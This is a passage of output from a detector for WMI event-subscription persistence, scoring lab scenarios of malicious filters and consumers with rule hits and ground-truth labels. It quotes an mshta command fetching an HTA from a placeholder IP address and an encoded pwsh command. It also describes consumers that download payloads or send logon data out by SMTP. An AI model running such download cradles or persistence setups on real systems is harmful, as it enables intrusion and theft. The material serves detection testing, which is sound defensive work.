+truth    : Multi-chain bundle mixing an allowlisted benign SCM subscription with a malicious mshta TEST-NET-2 subscription.
+------------------------------------------------------------------------------
+[    benign]   0  SCM Event Log Filter -> NTEventLogEventConsumer:SCM Event Log Consumer
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-32-544
+             query=select * from MSFT_SCMEventLogEvent
+             +0   R00 Matched signed baseline allow-list :: Object matches known-good entry 'builtin-scm-eventlog'. Exact query, class and namespace were required for the match.
+[ malicious] [BLOCKED] 100  Shell Launch Hook -> CommandLineEventConsumer:Shell Launch Helper
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-21-1004336348-1177238915-682003330-1001
+             query=SELECT * FROM __InstanceCreationEvent WITHIN 5 WHERE TargetInstance ISA 'Win32_Process' AND TargetInstance.Name = 'explorer.exe'
+             +30  R03 Network retrieval in consumer action :: Action references remote content (http://); a permanent subscription must not be a download cradle.
+             +25  R01 High-risk permanent consumer class :: CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.
+             +20  R14 WmiPrvSE spawned a suspicious child process :: Consumer execution produced: mshta.exe http://198.51.100.23/stage.hta
+             +15  R04 Command interpreter or LOLBin launch :: Action starts mshta.exe, which is typical for scripted execution but uncommon for monitoring consumers.
+             +15  R07 WQL watches a security-sensitive class :: Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.
+             +10  R08 High-frequency WQL polling :: WITHIN 5s causes very high-frequency polling.
+             +10  R09 Subscription created by a non-SYSTEM principal :: CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.
+             +10  R13 Activation logged under a user account :: Event 5861 for 'Shell Launch Hook' records user 'NT230LAB\student' rather than SYSTEM.
+
+==============================================================================
+scenario : DM04_orphan_filter_staged_trace  (label=1)
+category : malicious
+verdict  : SUSPICIOUS   score=56/100
+truth    : Orphan malicious Win32_ProcessStartTrace filter staged in custom namespace root\Staging without consumer/binding.
+------------------------------------------------------------------------------
+[suspicious]  56  Windows Update Trace Staging -> :
+             namespace=root\staging  event_ns=root\cimv2  creator=S-1-5-21-1004336348-1177238915-682003330-1001
+             query=SELECT * FROM Win32_ProcessStartTrace WHERE ProcessName = 'powershell.exe'
+             +15  R07 WQL watches a security-sensitive class :: Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.
+             +15  R10 Name masquerades as a trusted component :: Subscription name contains 'Windows Update', a common masquerading pattern for T1546.003.
+             +10  R09 Subscription created by a non-SYSTEM principal :: CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.
+             +10  R12 Dangling filter/consumer without binding :: A permanent object exists without a __FilterToConsumerBinding. It may be a leftover or an attempt to hide the chain.
+             +6   R11 Non-default WMI namespace :: filter/consumer stored in root\staging. Custom namespaces hide subscriptions from the usual root\subscription triage.
+
+==============================================================================
+scenario : DM05_orphan_consumer_staged_cmd  (label=1)
+category : malicious
+verdict  : MALICIOUS   score=100/100
+policy   : CRITICAL OVERRIDE (blocked=true, score forced to 100)
+truth    : Orphan malicious CommandLineEventConsumer carrying encoded PowerShell without filter or binding.
+------------------------------------------------------------------------------
+[ malicious] [BLOCKED] 100   -> CommandLineEventConsumer:Staged Encoded Runner
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-21-1004336348-1177238915-682003330-1001
+             query=
+             +25  R01 High-risk permanent consumer class :: CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.
+             +25  R02 Encoded or obfuscated action :: Consumer action contains an encoding/obfuscation primitive (-EncodedCommand, FromBase64String, [char[]] ...).
+             +15  R04 Command interpreter or LOLBin launch :: Action starts powershell.exe, which is typical for scripted execution but uncommon for monitoring consumers.
+             +10  R09 Subscription created by a non-SYSTEM principal :: CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.
+             +10  R12 Dangling filter/consumer without binding :: A permanent object exists without a __FilterToConsumerBinding. It may be a leftover or an attempt to hide the chain.
+
+==============================================================================
+scenario : DM06_missing_binding_unlinked_pair  (label=1)
+category : malicious
+verdict  : MALICIOUS   score=85/100
+truth    : Malicious filter and ActiveScriptEventConsumer with missing binding in repository (deleted after 5861 activation).
+------------------------------------------------------------------------------
+[suspicious]  55  Unlinked Process Watcher -> :
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-21-1004336348-1177238915-682003330-1001
+             query=SELECT * FROM __InstanceCreationEvent WITHIN 5 WHERE TargetInstance ISA 'Win32_Process' AND TargetInstance.Name = 'cmd.exe'
+             +15  R07 WQL watches a security-sensitive class :: Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.
+             +10  R08 High-frequency WQL polling :: WITHIN 5s causes very high-frequency polling.
+             +10  R09 Subscription created by a non-SYSTEM principal :: CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.
+             +10  R12 Dangling filter/consumer without binding :: A permanent object exists without a __FilterToConsumerBinding. It may be a leftover or an attempt to hide the chain.
+             +10  R13 Activation logged under a user account :: Event 5861 for 'Unlinked Process Watcher' records user 'NT230LAB\student' rather than SYSTEM.
+[ malicious]  85   -> ActiveScriptEventConsumer:Unlinked Script Payload
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-21-1004336348-1177238915-682003330-1001
+             query=
+             +25  R01 High-risk permanent consumer class :: ActiveScriptEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.
+             +15  R04 Command interpreter or LOLBin launch :: Action starts cmd.exe /c, which is typical for scripted execution but uncommon for monitoring consumers.
+             +15  R06 Scripting host abuse in inline script :: Inline script uses WScript.Shell to create processes or write files, the usual ActiveScriptEventConsumer payload.
+             +10  R05 User-writable target path :: Action references \Users\Public\, a location writable by non-privileged users (staging/marker location).
+             +10  R09 Subscription created by a non-SYSTEM principal :: CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.
+             +10  R12 Dangling filter/consumer without binding :: A permanent object exists without a __FilterToConsumerBinding. It may be a leftover or an attempt to hide the chain.
+
+==============================================================================
+scenario : DM07_dangling_binding_missing_filter  (label=1)
+category : malicious
+verdict  : MALICIOUS   score=100/100
+policy   : CRITICAL OVERRIDE (blocked=true, score forced to 100)
+truth    : Dangling __FilterToConsumerBinding pointing to a missing filter and an existing certutil CommandLineEventConsumer.
+------------------------------------------------------------------------------
+[ malicious] [BLOCKED] 100   -> CommandLineEventConsumer:Dangling Certutil Consumer
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-21-1004336348-1177238915-682003330-1001
+             query=
+             +30  R03 Network retrieval in consumer action :: Action references remote content (http://); a permanent subscription must not be a download cradle.
+             +25  R01 High-risk permanent consumer class :: CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.
+             +15  R04 Command interpreter or LOLBin launch :: Action starts certutil.exe, which is typical for scripted execution but uncommon for monitoring consumers.
+             +10  R05 User-writable target path :: Action references %TEMP%, a location writable by non-privileged users (staging/marker location).
+             +10  R09 Subscription created by a non-SYSTEM principal :: CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.
+             +4   R13 No 5861 activation record for repository object :: Subscription is present in the WMI repository but no corresponding WMI-Activity 5861 event was collected; verify logging coverage or log tampering.
+
+==============================================================================
+scenario : DM08_malicious_logfile_proc_recon  (label=1)
+category : malicious
+verdict  : MALICIOUS   score=78/100
+truth    : Malicious LogFileEventConsumer (+8) masquerading as telemetry and dumping Win32_Process command lines to C:\Users\Public.
+------------------------------------------------------------------------------
+[ malicious]  78  Windows Telemetry Proc Collector -> LogFileEventConsumer:Windows Telemetry Log Sink
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-21-1004336348-1177238915-682003330-1001
+             query=SELECT * FROM __InstanceCreationEvent WITHIN 5 WHERE TargetInstance ISA 'Win32_Process'
+             +15  R07 WQL watches a security-sensitive class :: Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.
+             +15  R10 Name masquerades as a trusted component :: Subscription name contains 'Windows Telemetry', a common masquerading pattern for T1546.003.
+             +10  R05 User-writable target path :: Action references \Users\Public\, a location writable by non-privileged users (staging/marker location).
+             +10  R08 High-frequency WQL polling :: WITHIN 5s causes very high-frequency polling.
+             +10  R09 Subscription created by a non-SYSTEM principal :: CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.
+             +10  R13 Activation logged under a user account :: Event 5861 for 'Windows Telemetry Proc Collector' records user 'NT230LAB\student' rather than SYSTEM.
+             +8   R01 Permanent consumer registered :: LogFileEventConsumer is a permanent consumer and needs an explicit business justification.
+
+==============================================================================
+scenario : DM09_malicious_logfile_logon_staging  (label=1)
+category : malicious
+verdict  : MALICIOUS   score=63/100
+truth    : Malicious LogFileEventConsumer (+8) in custom namespace root\HiddenAudit logging Win32_LogonSession to %APPDATA% (repo-only).
+------------------------------------------------------------------------------
+[ malicious]  63  Session Staging Filter -> LogFileEventConsumer:Session Staging File
+             namespace=root\HiddenAudit  event_ns=root\cimv2  creator=S-1-5-21-1004336348-1177238915-682003330-1001
+             query=SELECT * FROM __InstanceCreationEvent WITHIN 5 WHERE TargetInstance ISA 'Win32_LogonSession'
+             +15  R07 WQL watches a security-sensitive class :: Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.
+             +10  R05 User-writable target path :: Action references %APPDATA%, a location writable by non-privileged users (staging/marker location).
+             +10  R08 High-frequency WQL polling :: WITHIN 5s causes very high-frequency polling.
+             +10  R09 Subscription created by a non-SYSTEM principal :: CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.
+             +8   R01 Permanent consumer registered :: LogFileEventConsumer is a permanent consumer and needs an explicit business justification.
+             +6   R11 Non-default WMI namespace :: filter/consumer stored in root\HiddenAudit. Custom namespaces hide subscriptions from the usual root\subscription triage.
+             +4   R13 No 5861 activation record for repository object :: Subscription is present in the WMI repository but no corresponding WMI-Activity 5861 event was collected; verify logging coverage or log tampering.
+
+==============================================================================
+scenario : DM10_malicious_smtp_exfil_logon  (label=1)
+category : malicious
+verdict  : MALICIOUS   score=85/100
+truth    : Malicious SMTPEventConsumer (+10) triggered on Win32_LogonSession (WITHIN 2) with TEST-NET-2 exfiltration URI in body.
+------------------------------------------------------------------------------
+[ malicious]  85  Logon Relay Hook -> SMTPEventConsumer:Logon Relay Mailer
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-21-1004336348-1177238915-682003330-1001
+             query=SELECT * FROM __InstanceCreationEvent WITHIN 2 WHERE TargetInstance ISA 'Win32_LogonSession'
+             +30  R03 Network retrieval in consumer action :: Action references remote content (http://); a permanent subscription must not be a download cradle.
+             +15  R07 WQL watches a security-sensitive class :: Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.
+             +10  R01 Permanent consumer registered :: SMTPEventConsumer is a permanent consumer and needs an explicit business justification.
+             +10  R08 High-frequency WQL polling :: WITHIN 2s causes very high-frequency polling.
+             +10  R09 Subscription created by a non-SYSTEM principal :: CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.
+             +10  R13 Activation logged under a user account :: Event 5861 for 'Logon Relay Hook' records user 'NT230LAB\student' rather than SYSTEM.
+
+==============================================================================
+scenario : DM11_malicious_smtp_proc_beacon  (label=1)
+category : malicious
+verdict  : MALICIOUS   score=96/100
+truth    : Malicious SMTPEventConsumer (+10) in root\Exfil triggered by Win32_ProcessStartTrace with Invoke-WebRequest indicator.
+------------------------------------------------------------------------------
+[ malicious]  96  Defender Alert Forwarder -> SMTPEventConsumer:Defender Alert Relay
+             namespace=root\Exfil  event_ns=root\cimv2  creator=S-1-5-21-1004336348-1177238915-682003330-1001
+             query=SELECT * FROM Win32_ProcessStartTrace WHERE ProcessName = 'powershell.exe'
+             +30  R03 Network retrieval in consumer action :: Action references remote content (Invoke-WebRequest); a permanent subscription must not be a download cradle.
+             +15  R07 WQL watches a security-sensitive class :: Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.
+             +15  R10 Name masquerades as a trusted component :: Subscription name contains 'Defender', a common masquerading pattern for T1546.003.
+             +10  R01 Permanent consumer registered :: SMTPEventConsumer is a permanent consumer and needs an explicit business justification.
+             +10  R09 Subscription created by a non-SYSTEM principal :: CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.
+             +10  R13 Activation logged under a user account :: Event 5861 for 'Defender Alert Forwarder' records user 'NT230LAB\student' rather than SYSTEM.
+             +6   R11 Non-default WMI namespace :: filter/consumer stored in root\Exfil. Custom namespaces hide subscriptions from the usual root\subscription triage.
+
+==============================================================================
+scenario : DM12_malicious_nteventlog_spoof  (label=1)
+category : malicious
+verdict  : MALICIOUS   score=61/100
+truth    : Malicious NTEventLogEventConsumer (+5) masquerading as Service Control Manager on RegistryKeyChangeEvent.
+------------------------------------------------------------------------------
+[ malicious]  61  Service Control Manager Sync -> NTEventLogEventConsumer:Service Control Manager Log
+             namespace=root\SpoofAudit  event_ns=root\default  creator=S-1-5-21-1004336348-1177238915-682003330-1001
+             query=SELECT * FROM RegistryKeyChangeEvent WHERE Hive = 'HKEY_LOCAL_MACHINE' AND KeyPath = 'SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run'
+             +15  R07 WQL watches a security-sensitive class :: Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.
+             +15  R10 Name masquerades as a trusted component :: Subscription name contains 'Service Control Manager', a common masquerading pattern for T1546.003.
+             +10  R09 Subscription created by a non-SYSTEM principal :: CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.
+             +10  R13 Activation logged under a user account :: Event 5861 for 'Service Control Manager Sync' records user 'NT230LAB\student' rather than SYSTEM.
+             +6   R11 Non-default WMI namespace :: filter/consumer stored in root\SpoofAudit. Custom namespaces hide subscriptions from the usual root\subscription triage.
+             +5   R01 Permanent consumer registered :: NTEventLogEventConsumer is a permanent consumer and needs an explicit business justification.
+
+==============================================================================
+scenario : DM13_repo_only_no_5861_cmd  (label=1)
+category : malicious
+verdict  : MALICIOUS   score=85/100
+truth    : Repo-only malicious subscription (missing 5861): Service WQL triggers wscript.exe in %LOCALAPPDATA%.
+------------------------------------------------------------------------------
+[ malicious]  85  Service Sync Script -> CommandLineEventConsumer:Service Sync Runner
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-21-1004336348-1177238915-682003330-1001
+             query=SELECT * FROM __InstanceModificationEvent WITHIN 10 WHERE TargetInstance ISA 'Win32_Service'
+             +25  R01 High-risk permanent consumer class :: CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.
+             +15  R04 Command interpreter or LOLBin launch :: Action starts wscript.exe, which is typical for scripted execution but uncommon for monitoring consumers.
+             +15  R07 WQL watches a security-sensitive class :: Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.
+             +10  R05 User-writable target path :: Action references %LOCALAPPDATA%, a location writable by non-privileged users (staging/marker location).
+             +10  R09 Subscription created by a non-SYSTEM principal :: CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.
+             +6   R08 High-frequency WQL polling :: WITHIN 10s is a short polling interval.
+             +4   R13 No 5861 activation record for repository object :: Subscription is present in the WMI repository but no corresponding WMI-Activity 5861 event was collected; verify logging coverage or log tampering.
+
+==============================================================================
+scenario : DM14_event_only_fallback_jscript  (label=1)
+category : malicious
+verdict  : MALICIOUS   score=100/100
+policy   : CRITICAL OVERRIDE (blocked=true, score forced to 100)
+truth    : Event-only fallback: repository empty, 5861 preserves JScript ActiveScriptEventConsumer with MSXML2.XMLHTTP.
+------------------------------------------------------------------------------
+[ malicious] [BLOCKED] 100  Browser Sync Watcher -> ActiveScriptEventConsumer:Browser Sync Script
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-21-1004336348-1177238915-682003330-1001
+             query=SELECT * FROM __InstanceCreationEvent WITHIN 15 WHERE TargetInstance ISA 'Win32_Process' AND TargetInstance.Name = 'msedge.exe'
+             +30  R03 Network retrieval in consumer action :: Action references remote content (http://); a permanent subscription must not be a download cradle.
+             +25  R01 High-risk permanent consumer class :: ActiveScriptEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.
+             +15  R06 Scripting host abuse in inline script :: Inline script uses MSXML2.XMLHTTP to create processes or write files, the usual ActiveScriptEventConsumer payload.
+             +15  R07 WQL watches a security-sensitive class :: Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.
+             +10  R09 Subscription created by a non-SYSTEM principal :: CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.
+             +10  R13 Activation logged under a user account :: Event 5861 for 'Browser Sync Watcher' records user 'NT230LAB\student' rather than SYSTEM.
+             +6   R08 High-frequency WQL polling :: WITHIN 15s is a short polling interval.
+
+==============================================================================
+scenario : DM15_event_only_fallback_cmd_system  (label=1)
+category : malicious
+verdict  : MALICIOUS   score=100/100
+policy   : CRITICAL OVERRIDE (blocked=true, score forced to 100)
+truth    : Event-only fallback: CreatorSID=SYSTEM in 5861 body while activation User=student; bitsadmin transfer to %TEMP%.
+------------------------------------------------------------------------------
+[ malicious] [BLOCKED] 100  Background Fetch Job -> CommandLineEventConsumer:Background Fetch Action
+             namespace=root\subscription  event_ns=root\default  creator=S-1-5-18
+             query=SELECT * FROM __TimerEvent WHERE TimerID = 'BgFetchTimer'
+             +30  R03 Network retrieval in consumer action :: Action references remote content (http://); a permanent subscription must not be a download cradle.
+             +25  R01 High-risk permanent consumer class :: CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.
+             +15  R04 Command interpreter or LOLBin launch :: Action starts bitsadmin.exe, which is typical for scripted execution but uncommon for monitoring consumers.
+             +10  R05 User-writable target path :: Action references %TEMP%, a location writable by non-privileged users (staging/marker location).
+             +10  R13 Activation logged under a user account :: Event 5861 for 'Background Fetch Job' records user 'NT230LAB\student' rather than SYSTEM.
+
+==============================================================================
+scenario : DM16_duplicate_5861_mixed_users  (label=1)
+category : malicious
+verdict  : MALICIOUS   score=91/100
+truth    : Duplicate 5861 activation records (4 activations alternating SYSTEM and student) for rundll32 %APPDATA% consumer.
+------------------------------------------------------------------------------
+[ malicious]  91  Ext Loader Filter -> CommandLineEventConsumer:Ext Loader Consumer
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-21-1004336348-1177238915-682003330-1001
+             query=SELECT * FROM __InstanceCreationEvent WITHIN 15 WHERE TargetInstance ISA 'Win32_Process' AND TargetInstance.Name = 'calc.exe'
+             +25  R01 High-risk permanent consumer class :: CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.
+             +15  R04 Command interpreter or LOLBin launch :: Action starts rundll32.exe, which is typical for scripted execution but uncommon for monitoring consumers.
+             +15  R07 WQL watches a security-sensitive class :: Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.
+             +10  R05 User-writable target path :: Action references %APPDATA%, a location writable by non-privileged users (staging/marker location).
+             +10  R09 Subscription created by a non-SYSTEM principal :: CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.
+             +10  R13 Activation logged under a user account :: Event 5861 for 'Ext Loader Filter' records user 'NT230LAB\student' rather than SYSTEM.
+             +6   R08 High-frequency WQL polling :: WITHIN 15s is a short polling interval.
+
+==============================================================================
+scenario : DM17_reg_value_change_cmd  (label=1)
+category : malicious
+verdict  : MALICIOUS   score=85/100
+truth    : RegistryValueChangeEvent trigger on Run key writing marker to %LOCALAPPDATA%.
+------------------------------------------------------------------------------
+[ malicious]  85  RunValue Persistence Watcher -> CommandLineEventConsumer:RunValue Persistence Action
+             namespace=root\subscription  event_ns=root\default  creator=S-1-5-21-1004336348-1177238915-682003330-1001
+             query=SELECT * FROM RegistryValueChangeEvent WHERE Hive = 'HKEY_LOCAL_MACHINE' AND KeyPath = 'SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run' AND ValueName = 'Updater'
+             +25  R01 High-risk permanent consumer class :: CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.
+             +15  R04 Command interpreter or LOLBin launch :: Action starts cmd.exe /c, which is typical for scripted execution but uncommon for monitoring consumers.
+             +15  R07 WQL watches a security-sensitive class :: Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.
+             +10  R05 User-writable target path :: Action references %LOCALAPPDATA%, a location writable by non-privileged users (staging/marker location).
+             +10  R09 Subscription created by a non-SYSTEM principal :: CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.
+             +10  R13 Activation logged under a user account :: Event 5861 for 'RunValue Persistence Watcher' records user 'NT230LAB\student' rather than SYSTEM.
+
+==============================================================================
+scenario : DM18_instance_operation_logon  (label=1)
+category : malicious
+verdict  : MALICIOUS   score=100/100
+truth    : __InstanceOperationEvent (WITHIN 3) on Win32_LogonSession triggering inline VBScript WScript.Shell.
+------------------------------------------------------------------------------
+[ malicious] 100  Logon Session Hook -> ActiveScriptEventConsumer:Logon Session Action
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-21-1004336348-1177238915-682003330-1001
+             query=SELECT * FROM __InstanceOperationEvent WITHIN 3 WHERE TargetInstance ISA 'Win32_LogonSession'
+             +25  R01 High-risk permanent consumer class :: ActiveScriptEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.
+             +15  R04 Command interpreter or LOLBin launch :: Action starts cmd.exe /c, which is typical for scripted execution but uncommon for monitoring consumers.
+             +15  R06 Scripting host abuse in inline script :: Inline script uses WScript.Shell to create processes or write files, the usual ActiveScriptEventConsumer payload.
+             +15  R07 WQL watches a security-sensitive class :: Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.
+             +10  R05 User-writable target path :: Action references %TEMP%, a location writable by non-privileged users (staging/marker location).
+             +10  R08 High-frequency WQL polling :: WITHIN 3s causes very high-frequency polling.
+             +10  R09 Subscription created by a non-SYSTEM principal :: CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.
+             +10  R13 Activation logged under a user account :: Event 5861 for 'Logon Session Hook' records user 'NT230LAB\student' rather than SYSTEM.
+
+==============================================================================
+scenario : DM19_process_stop_trace_ps  (label=1)
+category : malicious
+verdict  : MALICIOUS   score=100/100
+policy   : CRITICAL OVERRIDE (blocked=true, score forced to 100)
+truth    : Win32_ProcessStopTrace (no WITHIN) launching pwsh.exe -enc with matching WmiPrvSE process telemetry.
+------------------------------------------------------------------------------
+[ malicious] [BLOCKED] 100  Process Exit Callback -> CommandLineEventConsumer:Process Exit Runner
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-21-1004336348-1177238915-682003330-1001
+             query=SELECT * FROM Win32_ProcessStopTrace WHERE ProcessName = 'svchost.exe'
+             +25  R01 High-risk permanent consumer class :: CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.
+             +25  R02 Encoded or obfuscated action :: Consumer action contains an encoding/obfuscation primitive (-EncodedCommand, FromBase64String, [char[]] ...).
+             +20  R14 WmiPrvSE spawned a suspicious child process :: Consumer execution produced: pwsh.exe -NoP -enc VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAiAE4AVAAyADMAMAAtAEQAMQAyAC0ATQBBAFIASwBFAFIAIgA=
+             +15  R04 Command interpreter or LOLBin launch :: Action starts pwsh.exe, which is typical for scripted execution but uncommon for monitoring consumers.
+             +15  R07 WQL watches a security-sensitive class :: Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.
+             +10  R09 Subscription created by a non-SYSTEM principal :: CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.
+             +10  R13 Activation logged under a user account :: Event 5861 for 'Process Exit Callback' records user 'NT230LAB\student' rather than SYSTEM.
+
+==============================================================================
+scenario : DM20_custom_event_ns_defender  (label=1)
+category : malicious
+verdict  : MALICIOUS   score=100/100
+truth    : Dual custom namespaces: filter stored in root\HiddenPersist watching event_namespace root\Microsoft\Windows\Defender.
+------------------------------------------------------------------------------
+[ malicious] 100  Defender Threat Callback -> CommandLineEventConsumer:Defender Threat Handler
+             namespace=root\HiddenPersist  event_ns=root\Microsoft\Windows\Defender  creator=S-1-5-21-1004336348-1177238915-682003330-1001
+             query=SELECT * FROM __InstanceCreationEvent WITHIN 5 WHERE TargetInstance ISA 'Win32_Process'
+             +25  R01 High-risk permanent consumer class :: CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.
+             +15  R04 Command interpreter or LOLBin launch :: Action starts regsvr32.exe, which is typical for scripted execution but uncommon for monitoring consumers.
+             +15  R07 WQL watches a security-sensitive class :: Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.
+             +15  R10 Name masquerades as a trusted component :: Subscription name contains 'Defender', a common masquerading pattern for T1546.003.
+             +12  R11 Non-default WMI namespace :: filter/consumer stored in root\HiddenPersist; events consumed from root\Microsoft\Windows\Defender. Custom namespaces hide subscriptions from the usual root\subscription triage.
+             +10  R05 User-writable target path :: Action references %PUBLIC%, a location writable by non-privileged users (staging/marker location).
+             +10  R08 High-frequency WQL polling :: WITHIN 5s causes very high-frequency polling.
+             +10  R09 Subscription created by a non-SYSTEM principal :: CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.
+             +10  R13 Activation logged under a user account :: Event 5861 for 'Defender Threat Callback' records user 'NT230LAB\student' rather than SYSTEM.
+
+==============================================================================
+scenario : DM21_query_case_whitespace_obf  (label=1)
+category : malicious
+verdict  : MALICIOUS   score=95/100
+truth    : Obfuscated lowercase/multiline/tabbed/double-quoted WQL query triggering cscript.exe in %APPDATA%.
+------------------------------------------------------------------------------
+[ malicious]  95  Doc Task Watcher -> CommandLineEventConsumer:Doc Task Runner
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-21-1004336348-1177238915-682003330-1001
+             query=select  *
+	from  __instancecreationevent
+	within  2
+	where  (targetinstance  isa  "win32_process")
+             +25  R01 High-risk permanent consumer class :: CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.
+             +15  R04 Command interpreter or LOLBin launch :: Action starts cscript.exe, which is typical for scripted execution but uncommon for monitoring consumers.
+             +15  R07 WQL watches a security-sensitive class :: Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.
+             +10  R05 User-writable target path :: Action references %APPDATA%, a location writable by non-privileged users (staging/marker location).
+             +10  R08 High-frequency WQL polling :: WITHIN 2s causes very high-frequency polling.
+             +10  R09 Subscription created by a non-SYSTEM principal :: CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.
+             +10  R13 Activation logged under a user account :: Event 5861 for 'Doc Task Watcher' records user 'NT230LAB\student' rather than SYSTEM.
+
+==============================================================================
+scenario : DM22_startup_command_within60  (label=1)
+category : malicious
+verdict  : MALICIOUS   score=91/100
+truth    : Win32_StartupCommand (WITHIN 60) paired with VBScript ADODB.Stream writing marker to %USERPROFILE%.
+------------------------------------------------------------------------------
+[ malicious]  91  Startup Entry Monitor -> ActiveScriptEventConsumer:Startup Entry Handler
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-21-1004336348-1177238915-682003330-1001
+             query=SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA 'Win32_StartupCommand'
+             +25  R01 High-risk permanent consumer class :: ActiveScriptEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.
+             +15  R06 Scripting host abuse in inline script :: Inline script uses ADODB.Stream to create processes or write files, the usual ActiveScriptEventConsumer payload.
+             +15  R07 WQL watches a security-sensitive class :: Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.
+             +10  R05 User-writable target path :: Action references %USERPROFILE%, a location writable by non-privileged users (staging/marker location).
+             +10  R09 Subscription created by a non-SYSTEM principal :: CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.
+             +10  R13 Activation logged under a user account :: Event 5861 for 'Startup Entry Monitor' records user 'NT230LAB\student' rather than SYSTEM.
